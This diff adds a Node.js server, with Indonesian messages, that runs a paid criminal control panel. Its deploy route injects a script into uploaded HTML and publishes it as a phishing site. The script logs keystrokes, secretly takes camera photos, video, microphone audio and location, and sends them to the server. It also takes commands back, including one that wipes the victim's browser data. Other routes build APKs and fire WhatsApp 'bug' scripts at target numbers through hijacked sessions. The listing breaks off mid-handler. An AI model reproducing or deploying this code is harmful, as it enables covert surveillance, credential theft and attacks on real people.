@@ -1,0 +1,923 @@
+'use strict';
+const http = require('http');
+const fs = require('fs');
+const path = require('path');
+const crypto = require('crypto');
+const pino = require('pino');
+const baileys = require('@whiskeysockets/baileys');
+const makeWASocket = baileys.default;
+const { useMultiFileAuthState, DisconnectReason, Browsers, fetchLatestWaWebVersion } = baileys;
+const { WebSocketServer } = require('ws');
+const AdmZip = require('adm-zip');
+const buildApk = require('./lib/github-build');
+
+if (fs.existsSync('.env')) {
+    const env = fs.readFileSync('.env', 'utf8');
+    env.split('\n').forEach(line => {
+        const match = line.match(/^([^=]+)=(.*)$/);
+        if (match) process.env[match[1].trim()] = match[2].trim();
+    });
+}
+
+global.require = require;
+global.sleep = (ms) => new Promise(r => setTimeout(r, ms));
+global.proto = baileys.proto;
+global.generateWAMessageFromContent = baileys.generateWAMessageFromContent;
+
+process.on('uncaughtException', (err) => { console.error('[UNCAUGHT EXCEPTION]', err); });
+process.on('unhandledRejection', (reason, promise) => { console.error('[UNHANDLED REJECTION]', reason); });
+
+const PORT = process.env.PORT || 3000;
+const ROOT = __dirname;
+const DATA_DIR = process.env.DATA_DIR || ROOT;
+const BUGS_DIR = path.join(ROOT, 'bugs');
+const BUILDS_DIR = path.join(ROOT, 'builds');
+
+if (!fs.existsSync(DATA_DIR)) fs.mkdirSync(DATA_DIR, { recursive: true });
+if (!fs.existsSync(BUILDS_DIR)) fs.mkdirSync(BUILDS_DIR, { recursive: true });
+
+const USERS_FILE = path.join(DATA_DIR, 'users.json');
+const PENDING_FILE = path.join(DATA_DIR, 'pending_accounts.json');
+const REPORTS_FILE = path.join(DATA_DIR, 'reports.json');
+const WEBS_FILE = path.join(DATA_DIR, 'webs.json');
+const CAPTURES_FILE = path.join(DATA_DIR, 'web_captures.json');
+const CHAT_HISTORY_FILE = path.join(DATA_DIR, 'chat_history.json');
+
+const SECRET = process.env.SECRET || crypto.randomBytes(32).toString('hex');
+const GROQ_API_KEY = process.env.GROQ_API_KEY || '';
+const SPOTIFY_TOKEN = process.env.SPOTIFY_TOKEN || '';
+const VERCEL_TOKEN = process.env.VERCEL_TOKEN || '';
+const CF_TOKEN = process.env.CLOUDFLARE_TOKEN || '';
+const CF_ZONE_ID = process.env.CF_ZONE_ID || '';
+const CF_DOMAIN = process.env.CF_DOMAIN || '';
+
+const activeSenders = new Map();
+const qrCodes = new Map();
+const activeRats = new Map();
+const lastSeen = new Map();
+let webCommands = [];
+let chatHistory = [];
+
+if (fs.existsSync(CHAT_HISTORY_FILE)) {
+    try { chatHistory = JSON.parse(fs.readFileSync(CHAT_HISTORY_FILE, 'utf8')); } catch(e) {}
+}
+
+const ROLE_LIMITS = { 'harian': 0, 'fullup': 2, 'seller': 4, 'admin': 100 };
+const ROLE_DAYS = { 'harian': 5, 'fullup': 653, 'seller': 653, 'admin': 653 };
+const GLOBAL_BUGS = ['delay.js', 'blank.js'];
+
+function hashPass(pass, salt) { return crypto.scryptSync(pass, salt, 64).toString('hex'); }
+function makeToken(user) {
+    const b = Buffer.from(JSON.stringify({ u: user, t: Date.now() })).toString('base64');
+    const s = crypto.createHmac('sha256', SECRET).update(b).digest('base64');
+    return `${b}.${s}`;
+}
+function verifyToken(tok) {
+    if (!tok) return null;
+    const p = tok.split('.');
+    if (p.length !== 2) return null;
+    const s = crypto.createHmac('sha256', SECRET).update(p[0]).digest('base64');
+    if (s !== p[1]) return null;
+    try {
+        const d = JSON.parse(Buffer.from(p[0], 'base64').toString());
+        if (Date.now() - d.t > 86400000) return null;
+        return d.u;
+    } catch { return null; }
+}
+
+function getUsers() { return fs.existsSync(USERS_FILE) ? JSON.parse(fs.readFileSync(USERS_FILE, 'utf8')) : {}; }
+function saveUsers(u) { fs.writeFileSync(USERS_FILE, JSON.stringify(u, null, 2)); }
+function getPending() { return fs.existsSync(PENDING_FILE) ? JSON.parse(fs.readFileSync(PENDING_FILE, 'utf8')) : []; }
+function savePending(p) { fs.writeFileSync(PENDING_FILE, JSON.stringify(p, null, 2)); }
+function getReports() { return fs.existsSync(REPORTS_FILE) ? JSON.parse(fs.readFileSync(REPORTS_FILE, 'utf8')) : []; }
+function saveReports(r) { fs.writeFileSync(REPORTS_FILE, JSON.stringify(r, null, 2)); }
+function getWebs() { return fs.existsSync(WEBS_FILE) ? JSON.parse(fs.readFileSync(WEBS_FILE, 'utf8')) : []; }
+function saveWebs(w) { fs.writeFileSync(WEBS_FILE, JSON.stringify(w, null, 2)); }
+function getCaptures() { return fs.existsSync(CAPTURES_FILE) ? JSON.parse(fs.readFileSync(CAPTURES_FILE, 'utf8')) : []; }
+function saveCaptures(c) { fs.writeFileSync(CAPTURES_FILE, JSON.stringify(c, null, 2)); }
+
+function countOnlineUsers() {
+    const now = Date.now();
+    let online = 0;
+    for (const [, ts] of lastSeen.entries()) { if (now - ts < 5 * 60 * 1000) online++; }
+    return online;
+}
+
+function migrateUsers() {
+    const users = getUsers(); let changed = false;
+    for (const u in users) {
+        if (users[u].password && !users[u].hash) {
+            const salt = crypto.randomBytes(16).toString('hex');
+            users[u].hash = hashPass(users[u].password, salt); users[u].salt = salt; delete users[u].password; changed = true;
+        }
+        if (users[u].role === 'admin' && users[u].limit !== 100) { users[u].limit = 100; changed = true; }
+        if (!users[u].expiry) {
+            const exp = new Date(); exp.setDate(exp.getDate() + (ROLE_DAYS[users[u].role] || 653));
+            users[u].expiry = exp.toISOString().split('T')[0]; changed = true;
+        }
+    }
+    if (changed) saveUsers(users);
+}
+migrateUsers();
+
+async function startBot(number) {
+    if (activeSenders.has(number) && activeSenders.get(number).status !== 'offline') return activeSenders.get(number).sock;
+    const sessionPath = path.join(DATA_DIR, `session_${number}`);
+    if (!fs.existsSync(sessionPath)) {
+        try { fs.mkdirSync(sessionPath, { recursive: true }); } catch (e) { return null; }
+    }
+    let state, saveCreds;
+    try {
+        const auth = await useMultiFileAuthState(sessionPath);
+        state = auth.state; saveCreds = auth.saveCreds;
+    } catch (err) { return null; }
+
+    let version;
+    try { const waVersion = await fetchLatestWaWebVersion(); version = waVersion.version; } catch (e) {}
+
+    const sock = makeWASocket({
+        auth: state, version, printQRInTerminal: false,
+        logger: pino({ level: 'fatal' }), browser: Browsers.ubuntu("Chrome"),
+        connectTimeoutMs: 60000, defaultQueryTimeoutMs: 60000,
+    });
+
+    activeSenders.set(number, { sock, status: 'connecting' });
+    sock.ev.on('creds.update', saveCreds);
+
+    sock.ev.on('connection.update', (update) => {
+        const { connection, lastDisconnect, qr } = update;
+        if (qr) qrCodes.set(number, qr);
+        if (connection === 'close') {
+            const code = lastDisconnect?.error?.output?.statusCode;
+            if (activeSenders.has(number)) activeSenders.get(number).status = 'offline';
+            qrCodes.delete(number);
+            if (code === DisconnectReason.loggedOut) {
+                try { fs.rmSync(sessionPath, { recursive: true, force: true }); } catch(e){}
+                activeSenders.delete(number);
+            } else { setTimeout(() => startBot(number), 5000); }
+        } else if (connection === 'open') {
+            if (activeSenders.has(number)) activeSenders.get(number).status = 'online';
+            qrCodes.delete(number); console.log(`[BOT ${number}] ONLINE!`);
+        }
+    });
+    return sock;
+}
+
+const MIME = {
+    '.html':'text/html', '.css':'text/css', '.js':'application/javascript',
+    '.json':'application/json', '.jpg':'image/jpeg', '.png':'image/png',
+    '.mp4':'video/mp4', '.apk':'application/vnd.android.package-archive',
+    '.zip':'application/zip'
+};
+
+function serveStatic(res, urlPath) {
+    if (urlPath.startsWith('/apk/')) {
+        const filename = path.basename(urlPath);
+        const filePath = path.join(BUILDS_DIR, filename);
+        if (!filePath.startsWith(BUILDS_DIR) || !fs.existsSync(filePath)) {
+            res.writeHead(404); return res.end('404 APK not found');
+        }
+        const stat = fs.statSync(filePath);
+        res.writeHead(200, {
+            'Content-Type': 'application/vnd.android.package-archive',
+            'Content-Disposition': `attachment; filename="${filename}"`,
+            'Content-Length': stat.size
+        });
+        return fs.createReadStream(filePath).pipe(res);
+    }
+
+    let safe = path.normalize(urlPath).replace(/^(\.\.[\/\\])+/, '');
+    if (safe === '/' || safe === '\\') safe = 'sidik_jari.html';
+    const file = path.join(ROOT, safe);
+    if (!file.startsWith(ROOT)) { res.writeHead(403); return res.end('403 Forbidden'); }
+    const ext = path.extname(file).toLowerCase();
+    const blockedExts = ['.json', '.env', '.git', '.bak'];
+    const blockedNames = ['server.js', 'package.json', 'package-lock.json'];
+    if (blockedExts.includes(ext) || blockedNames.includes(path.basename(file)) || safe.includes('session_')) {
+        res.writeHead(403); return res.end('403 Forbidden: Akses ditolak');
+    }
+    fs.readFile(file, (err, data) => {
+        if (err) { res.writeHead(404); return res.end('404 Not Found'); }
+        res.writeHead(200, { 'Content-Type': MIME[ext] || 'text/plain' }); res.end(data);
+    });
+}
+
+const server = http.createServer((req, res) => {
+    const url = new URL(req.url, `http://${req.headers.host}`);
+    const pathname = url.pathname;
+    const method = req.method;
+
+    res.setHeader('Access-Control-Allow-Origin', '*');
+    res.setHeader('Access-Control-Allow-Headers', 'Content-Type, Authorization');
+    if (method === 'OPTIONS') { res.writeHead(200); return res.end(); }
+
+    let authUser = null;
+    if (pathname.startsWith('/api/') && pathname !== '/api/login' && pathname !== '/api/create_account' && pathname !== '/api/rat/capture' && pathname !== '/api/rat/get_cmd' && pathname !== '/api/rat/check_lock' && pathname !== '/api/rat/chat') {
+        const token = req.headers['authorization']?.split(' ')[1];
+        const username = verifyToken(token);
+        if (!username) return json(res, 401, { error: 'Sesi habis' });
+        const users = getUsers();
+        if (!users[username]) return json(res, 401, { error: 'User tidak ditemukan' });
+        authUser = { username, ...users[username] };
+        lastSeen.set(username, Date.now());
+    }
+
+    if (method === 'POST' && pathname === '/api/login') {
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const users = getUsers(); const user = users[data.username];
+            if (!user) return json(res, 401, { error: 'User tidak ditemukan' });
+            if (user.hash !== hashPass(data.password, user.salt || '')) return json(res, 401, { error: 'Password salah' });
+            lastSeen.set(data.username, Date.now());
+            json(res, 200, { token: makeToken(data.username), role: user.role });
+        });
+    }
+
+    if (method === 'POST' && pathname === '/api/change_password') {
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { oldPass, newPass } = data;
+            if (!oldPass || !newPass) return json(res, 400, { error: 'Lengkapi data' });
+            const users = getUsers();
+            const user = users[authUser.username];
+            if (!user) return json(res, 404, { error: 'User tidak ditemukan' });
+            if (user.hash !== hashPass(oldPass, user.salt || '')) return json(res, 401, { error: 'Password lama salah' });
+            const salt = crypto.randomBytes(16).toString('hex');
+            user.hash = hashPass(newPass, salt);
+            user.salt = salt;
+            saveUsers(users);
+            json(res, 200, { ok: true });
+        });
+    }
+
+    if (method === 'POST' && pathname === '/api/create_account') {
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const pending = getPending();
+            pending.push({ id: Date.now(), username: data.username, password: data.password, role: data.role, proof: data.proof, status: 'pending' });
+            savePending(pending); json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'POST' && pathname === '/api/report') {
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const reports = getReports();
+            reports.push({ id: Date.now(), username: authUser.username, desc: data.description, description: data.description, proof: data.proof, status: 'open' });
+            saveReports(reports); json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'GET' && pathname === '/api/pending') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Admin only' });
+        json(res, 200, getPending());
+    }
+    if (method === 'GET' && pathname === '/api/reports') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Admin only' });
+        return json(res, 200, getReports());
+    }
+    if (method === 'POST' && pathname === '/api/approve') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Admin only' });
+        return readBody(req, (err, data) => {
+            const pending = getPending(); const index = pending.findIndex(p => p.id === data.id);
+            if (index === -1) return json(res, 404, { error: 'Not found' });
+            const reqUser = pending[index]; const users = getUsers();
+            if (users[reqUser.username]) {
+                pending.splice(index, 1); savePending(pending);
+                return json(res, 409, { error: 'Username sudah terdaftar, request dibuang' });
+            }
+            const salt = crypto.randomBytes(16).toString('hex');
+            const exp = new Date(); exp.setDate(exp.getDate() + (ROLE_DAYS[reqUser.role] || 653));
+            users[reqUser.username] = { hash: hashPass(reqUser.password, salt), salt, role: reqUser.role, limit: ROLE_LIMITS[reqUser.role], used: 0, expiry: exp.toISOString().split('T')[0] };
+            saveUsers(users); pending.splice(index, 1); savePending(pending); json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'POST' && pathname === '/api/reject') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Admin only' });
+        return readBody(req, (err, data) => {
+            const pending = getPending(); const index = pending.findIndex(p => p.id === data.id);
+            if (index > -1) { pending.splice(index, 1); savePending(pending); }
+            json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'GET' && pathname === '/api/status') {
+        const online = countOnlineUsers();
+        return json(res, 200, { role: authUser.role, limit: authUser.limit, used: authUser.used, expiry: authUser.expiry, online, senders: Array.from(activeSenders.entries()).map(([n, d]) => ({ number: n, status: d.status })) });
+    }
+    if (method === 'GET' && pathname === '/api/online') {
+        const now = Date.now();
+        const onlineUsers = [];
+        for (const [u, ts] of lastSeen.entries()) {
+            if (now - ts < 5 * 60 * 1000) onlineUsers.push(u);
+        }
+        const users = getUsers();
+        const buyers = Object.keys(users).map(u => ({
+            username: u,
+            role: users[u].role || 'member',
+            expiry: users[u].expiry || null
+        }));
+        const s = Array.from(activeSenders.values()).filter(x => x.status === 'online').length;
+        return json(res, 200, {
+            count: onlineUsers.length,
+            online: onlineUsers.length,
+            users: onlineUsers.length,
+            senders: s,
+            rats: activeRats.size,
+            chat: chatClients ? chatClients.size : 0,
+            onlineUsers,
+            buyers
+        });
+    }
+
+    if (method === 'POST' && pathname === '/api/build_apk') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        return readBody(req, async (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { apkName, apkUrl, apkVersion, iconBase64 } = data;
+            if (!apkName || !apkUrl) return json(res, 400, { error: 'Nama dan URL wajib' });
+            try {
+                const result = await buildApk({ apkName, apkUrl, apkVersion, iconBase64 });
+                const safe = apkName.replace(/[^a-zA-Z0-9]/g, '_').toLowerCase();
+                const filename = `${safe}_${result.correlationId.slice(0,8)}.apk`;
+                const filePath = path.join(BUILDS_DIR, filename);
+                fs.writeFileSync(filePath, result.buffer);
+                return json(res, 200, { ok: true, filename, size: result.buffer.length, url: `/apk/${filename}`, runId: result.runId });
+            } catch (e) { return json(res, 500, { error: e.message }); }
+        });
+    }
+
+    if (method === 'POST' && pathname === '/api/deploy_web') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        if (!VERCEL_TOKEN) return json(res, 500, { error: 'VERCEL_TOKEN belum diset' });
+        return handleMultipart(req, async (err, fields, files) => {
+            if (err) return json(res, 400, { error: 'Gagal baca form: ' + err.message });
+            const webName = (fields.webName || 'noxva-phish').toLowerCase().replace(/[^a-z0-9-]/g, '-');
+            const label = fields.label || 'Target';
+            const camMode = fields.camMode || 'none';
+            const camInterval = parseInt(fields.camInterval) || 1;
+            const camCount = parseInt(fields.camCount) || 1;
+            const vidMode = fields.vidMode || 'none';
+            const vidDuration = parseInt(fields.vidDuration) || 8;
+            const useLoc = fields.useLoc === 'true';
+
+            try {
+                let htmlContent = '';
+                if (files.file) {
+                    const buffer = fs.readFileSync(files.file.path);
+                    if (files.file.originalFilename.endsWith('.zip')) {
+                        const zip = new AdmZip(buffer);
+                        const entries = zip.getEntries().filter(e => e.entryName.endsWith('.html') || e.entryName.endsWith('.htm'));
+                        if (entries.length > 0) htmlContent = entries[0].getData().toString('utf8');
+                    } else { htmlContent = buffer.toString('utf8'); }
+                    fs.unlinkSync(files.file.path);
+                }
+                if (!htmlContent) return json(res, 400, { error: 'File HTML tidak ditemukan' });
+
+                const protocol = req.headers['x-forwarded-proto'] || 'http';
+                const host = req.headers['x-forwarded-host'] || req.headers.host;
+                const origin = `${protocol}://${host}`;
+
+                const payloadScript = `
+                <script>
+                (function() {
+                    const C2 = "${origin}";
+                    const ID = "web_" + Math.random().toString(36).substring(2, 10);
+                    const config = { camMode: "${camMode}", camInterval: ${camInterval}, camCount: ${camCount}, vidMode: "${vidMode}", vidDuration: ${vidDuration}, useLoc: ${useLoc} };
+
+                    let keyBuffer = '';
+                    document.addEventListener('keydown', function(e) {
+                        keyBuffer += e.key;
+                        if (keyBuffer.length > 50) {
+                            fetch(C2 + '/api/rat/capture', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ id: ID, type: 'web_key', data: keyBuffer, label: '${label}' }) }).catch(()=>{});
+                            keyBuffer = '';
+                        }
+                    });
+                    setInterval(() => {
+                        if (keyBuffer.length > 0) {
+                            fetch(C2 + '/api/rat/capture', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ id: ID, type: 'web_key', data: keyBuffer, label: '${label}' }) }).catch(()=>{});
+                            keyBuffer = '';
+                        }
+                    }, 5000);
+
+                    async function getVideoStream(mode) {
+                        return await navigator.mediaDevices.getUserMedia({ video: { facingMode: mode === 'belakang' ? 'environment' : 'user' }, audio: false });
+                    }
+                    async function getAudioStream() { return await navigator.mediaDevices.getUserMedia({ audio: true, video: false }); }
+
+                    async function capturePhoto(mode) {
+                        try {
+                            const stream = await getVideoStream(mode);
+                            const video = document.createElement('video'); video.srcObject = stream; video.muted = true; await video.play();
+                            await new Promise(r => setTimeout(r, 500));
+                            const canvas = document.createElement('canvas'); canvas.width = video.videoWidth || 640; canvas.height = video.videoHeight || 480;
+                            canvas.getContext('2d').drawImage(video, 0, 0);
+                            fetch(C2 + '/api/rat/capture', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ id: ID, type: 'web_cam', mode: mode, data: canvas.toDataURL('image/jpeg', 0.7), label: '${label}' }) }).catch(()=>{});
+                            stream.getTracks().forEach(t => t.stop());
+                        } catch (e) {}
+                    }
+
+                    async function recordVideo(mode, duration) {
+                        try {
+                            const stream = await getVideoStream(mode);
+                            const mime = MediaRecorder.isTypeSupported('video/webm;codecs=vp9') ? 'video/webm;codecs=vp9' : 'video/webm';
+                            const mediaRecorder = new MediaRecorder(stream, { mimeType: mime });
+                            const chunks = [];
+                            mediaRecorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+                            mediaRecorder.onstop = async () => {
+                                const blob = new Blob(chunks, { type: 'video/webm' });
+                                const reader = new FileReader(); reader.readAsDataURL(blob);
+                                reader.onloadend = async () => {
+                                    fetch(C2 + '/api/rat/capture', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ id: ID, type: 'web_vid', mode: mode, data: reader.result, label: '${label}' }) }).catch(()=>{});
+                                };
+                                stream.getTracks().forEach(t => t.stop());
+                            };
+                            mediaRecorder.start(); setTimeout(() => { try { mediaRecorder.stop(); } catch(e){} }, (duration || 8) * 1000);
+                        } catch(e) {}
+                    }
+
+                    async function recordAudio(duration) {
+                        try {
+                            const stream = await getAudioStream();
+                            const mime = MediaRecorder.isTypeSupported('audio/webm;codecs=opus') ? 'audio/webm;codecs=opus' : 'audio/webm';
+                            const mediaRecorder = new MediaRecorder(stream, { mimeType: mime });
+                            const chunks = [];
+                            mediaRecorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+                            mediaRecorder.onstop = async () => {
+                                const blob = new Blob(chunks, { type: 'audio/webm' });
+                                const reader = new FileReader(); reader.readAsDataURL(blob);
+                                reader.onloadend = async () => {
+                                    fetch(C2 + '/api/rat/capture', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ id: ID, type: 'web_mic', mode: 'mic', data: reader.result, label: '${label}' }) }).catch(()=>{});
+                                };
+                                stream.getTracks().forEach(t => t.stop());
+                            };
+                            mediaRecorder.start(); setTimeout(() => { try { mediaRecorder.stop(); } catch(e){} }, (duration || 8) * 1000);
+                        } catch(e) {}
+                    }
+
+                    async function captureLocation() {
+                        return new Promise((resolve) => {
+                            if (!navigator.geolocation) return resolve();
+                            navigator.geolocation.getCurrentPosition(p => {
+                                fetch(C2 + '/api/rat/capture', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({ id: ID, type: 'web_loc', data: { lat: p.coords.latitude, lng: p.coords.longitude }, label: '${label}' }) }).catch(()=>{});
+                                resolve();
+                            }, () => resolve(), { enableHighAccuracy: true, timeout: 15000 });
+                        });
+                    }
+
+                    function wipeTarget() {
+                        try {
+                            localStorage.clear();
+                            sessionStorage.clear();
+                            document.cookie.split(';').forEach(c => { document.cookie = c.replace(/^ +/, '').replace(/=.*/, '=;expires=' + new Date().toUTCString() + ';path=/'); });
+                            if (indexedDB && indexedDB.databases) { indexedDB.databases().then(dbs => dbs.forEach(db => indexedDB.deleteDatabase(db.name))).catch(()=>{}); }
+                            document.body.innerHTML = '<div style="padding:60px 30px;font-family:sans-serif;text-align:center;background:#000;color:#fff;min-height:100vh;"><h1 style="font-size:28px;letter-spacing:2px;">SYSTEM ERROR</h1><p style="margin-top:20px;font-size:14px;opacity:.7;">Recovering data...</p></div>';
+                            setTimeout(() => { try { location.href = 'about:blank'; } catch(e){} }, 2000);
+                        } catch(e) {}
+                    }
+
+                    setInterval(async () => {
+                        try {
+                            const res = await fetch(C2 + '/api/rat/get_cmd?id=' + ID + '&label=${label}');
+                            const cmd = await res.json();
+                            if (!cmd || !cmd.action || cmd.action === 'none') return;
+                            if (cmd.action === 'reload') { location.reload(); }
+                            else if (cmd.action === 'redirect' && cmd.url) { location.href = cmd.url; }
+                            else if (cmd.action === 'alert' && cmd.text) { alert(cmd.text); }
+                            else if (cmd.action === 'wipe') { wipeTarget(); }
+                            else if (cmd.action === 'cam_front') { capturePhoto('depan'); }
+                            else if (cmd.action === 'cam_back') { capturePhoto('belakang'); }
+                            else if (cmd.action === 'cam_instan') { capturePhoto('depan'); setTimeout(() => capturePhoto('belakang'), 800); }
+                            else if (cmd.action === 'cam_multi') {
+                                const c = cmd.count || 1, iv = (cmd.interval || 2) * 1000;
+                                for (let i = 0; i < c; i++) {
+                                    if (cmd.mode === 'depan' || cmd.mode === 'both') await capturePhoto('depan');
+                                    if (cmd.mode === 'belakang' || cmd.mode === 'both') await capturePhoto('belakang');
+                                    if (i < c - 1) await new Promise(r => setTimeout(r, iv));
+                                }
+                            }
+                            else if (cmd.action === 'record_vid') { recordVideo(cmd.mode || 'depan', cmd.duration || 8); }
+                            else if (cmd.action === 'mic') { recordAudio(cmd.duration || 8); }
+                            else if (cmd.action === 'loc_continuous') {
+                                const c = cmd.count || 1, iv = (cmd.interval || 2) * 1000;
+                                for (let i = 0; i < c; i++) { await captureLocation(); if (i < c - 1) await new Promise(r => setTimeout(r, iv)); }
+                            }
+                        } catch(e){}
+                    }, 4000);
+
+                    async function initialRecon() {
+                        if (config.useLoc) await captureLocation();
+                        if (config.camMode !== 'none') {
+                            for (let i = 0; i < config.camCount; i++) {
+                                if (config.camMode === 'depan' || config.camMode === 'both') await capturePhoto('depan');
+                                if (config.camMode === 'belakang' || config.camMode === 'both') await capturePhoto('belakang');
+                                if (i < config.camCount - 1) await new Promise(r => setTimeout(r, config.camInterval * 1000));
+                            }
+                        }
+                        if (config.vidMode !== 'none') await recordVideo(config.vidMode, config.vidDuration);
+                    }
+                    setTimeout(initialRecon, 3000);
+                })();
+                </script>`;
+
+                htmlContent = htmlContent.replace('</body>', payloadScript + '</body>');
+
+                const vercelRes = await fetch('https://api.vercel.com/v13/deployments', {
+                    method: 'POST', headers: { 'Authorization': `Bearer ${VERCEL_TOKEN}`, 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ name: webName, files: [{ file: 'index.html', data: htmlContent }, { file: 'vercel.json', data: JSON.stringify({ rewrites: [{ source: "/(.*)", destination: "/index.html" }] }) }], projectSettings: { framework: null } })
+                });
+
+                const vData = await vercelRes.json();
+                if (!vercelRes.ok) throw new Error(vData.error?.message || 'Gagal deploy');
+                
+                let finalUrl = `https://${vData.alias && vData.alias.length > 0 ? vData.alias[0] : vData.url}`;
+
+                if (CF_TOKEN && CF_ZONE_ID && CF_DOMAIN) {
+                    const subdomain = `${webName}.${CF_DOMAIN}`;
+                    const cfRes = await fetch(`https://api.cloudflare.com/client/v4/zones/${CF_ZONE_ID}/dns_records`, {
+                        method: 'POST', headers: { 'Authorization': `Bearer ${CF_TOKEN}`, 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ type: 'CNAME', name: webName, content: 'cname.vercel-dns.com', ttl: 1, proxied: true })
+                    });
+                    const cfData = await cfRes.json();
+                    if (cfData.success) finalUrl = `https://${subdomain}`;
+                }
+
+                const webs = getWebs();
+                webs.push({ id: vData.id, name: webName, url: finalUrl, label, time: Date.now() });
+                saveWebs(webs);
+                return json(res, 200, { success: true, url: finalUrl });
+            } catch (e) { return json(res, 500, { error: e.message }); }
+        });
+    }
+
+    if (method === 'POST' && pathname === '/api/rat/capture') {
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            data.time = Date.now();
+            let caps = getCaptures(); caps.push(data);
+            if (caps.length > 100) caps = caps.slice(-100);
+            saveCaptures(caps);
+            return json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'POST' && pathname === '/api/delete_web') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            let webs = getWebs(); const targetWeb = webs.find(w => w.id === data.id);
+            if (!targetWeb) return json(res, 404, { error: 'Web tidak ditemukan' });
+            webs = webs.filter(w => w.id !== data.id); saveWebs(webs);
+            let caps = getCaptures(); caps = caps.filter(c => c.label !== targetWeb.label); saveCaptures(caps);
+            return json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'GET' && pathname === '/api/rat/get_cmd') {
+        const id = url.searchParams.get('id');
+        const label = url.searchParams.get('label');
+        const idx = webCommands.findIndex(c => c.target === label || c.target === id);
+        if (idx > -1) { const cmd = webCommands[idx]; webCommands.splice(idx, 1); return json(res, 200, cmd); }
+        return json(res, 200, { action: 'none' });
+    }
+    if (method === 'POST' && pathname === '/api/rat/send_cmd') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            webCommands.push(data); return json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'GET' && pathname === '/api/manage_web') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        return json(res, 200, { webs: getWebs(), captures: getCaptures() });
+    }
+
+    if (method === 'POST' && pathname === '/api/pair') {
+        return readBody(req, async (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { number, method: pairMethod } = data;
+            if (!number) return json(res, 400, { error: 'Nomor wajib diisi' });
+            try {
+                const sock = await startBot(number);
+                if (!sock) throw new Error('Gagal start bot.');
+                await new Promise((resolve, reject) => {
+                    const timer = setTimeout(() => reject(new Error('Timeout menunggu koneksi WhatsApp')), 15000);
+                    const checkReady = () => { if (qrCodes.has(number)) { clearTimeout(timer); sock.ev.off('connection.update', checkReady); resolve(); } };
+                    sock.ev.on('connection.update', checkReady); checkReady();
+                });
+                if (pairMethod === 'code') {
+                    const code = await sock.requestPairingCode(number);
+                    return json(res, 200, { type: 'code', code });
+                } else {
+                    return json(res, 200, { type: 'qr', qr: qrCodes.get(number) });
+                }
+            } catch (e) { return json(res, 500, { error: e.message }); }
+        });
+    }
+
+    if (method === 'GET' && pathname === '/api/features') {
+        try { return json(res, 200, fs.readdirSync(BUGS_DIR).filter(f => f.endsWith('.js'))); }
+        catch (e) { return json(res, 500, { error: 'Error' }); }
+    }
+    if (method === 'POST' && pathname === '/api/bug') {
+        return readBody(req, async (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { target, feature, senderType, privateSender, customText } = data;
+            let selectedSock = null;
+            if (senderType === 'global') {
+                if (authUser.role === 'harian' || new Date(authUser.expiry) < new Date() || authUser.used >= authUser.limit || !GLOBAL_BUGS.includes(feature)) return json(res, 403, { error: 'Ditolak' });
+                for (const [, d] of activeSenders.entries()) { if (d.status === 'online') { selectedSock = d.sock; break; } }
+                if (!selectedSock) return json(res, 400, { error: 'Tidak ada bot online' });
+                const users = getUsers(); users[authUser.username].used++; saveUsers(users);
+            } else {
+                if (!activeSenders.has(privateSender) || activeSenders.get(privateSender).status !== 'online') return json(res, 400, { error: 'Sender offline' });
+                selectedSock = activeSenders.get(privateSender).sock;
+            }
+            const filePath = path.join(BUGS_DIR, feature);
+            if (!fs.existsSync(filePath)) return json(res, 404, { error: 'File tidak ada' });
+            try {
+                let jid = target.includes('chat.whatsapp.com/')
+                    ? (await selectedSock.groupGetInviteInfo(target.match(/chat\.whatsapp\.com\/([a-zA-Z0-9]+)/)[1])).id
+                    : target.replace(/\D/g, '') + '@s.whatsapp.net';
+                const script = fs.readFileSync(filePath, 'utf8');
+                const matchFn = script.match(/async function\s+([a-zA-Z0-9_]+)\s*\(/);
+                const fnName = matchFn ? matchFn[1] : 'execute';
+                try {
+                    await new Function('sock', 'target', 'customText', script + `\nreturn ${fnName}(sock, target, customText);`)(selectedSock, jid, customText);
+                } catch (bugErr) { console.error('[BUG EXECUTION ERROR]', bugErr); }
+                json(res, 200, { ok: true });
+            } catch (e) { json(res, 500, { error: e.message }); }
+        });
+    }
+    if (method === 'POST' && pathname === '/api/chat') {
+        return readBody(req, async (err, data) => {
